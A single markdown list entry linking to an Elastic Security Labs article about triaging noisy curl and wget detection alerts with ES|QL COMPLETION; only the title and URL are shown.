+- [Elastic Security Labs: Triaging noisy curl and wget alerts with ES|QL COMPLETION](https://www.elastic.co/security-labs/esql-completion-curl-wget-detection-triage)
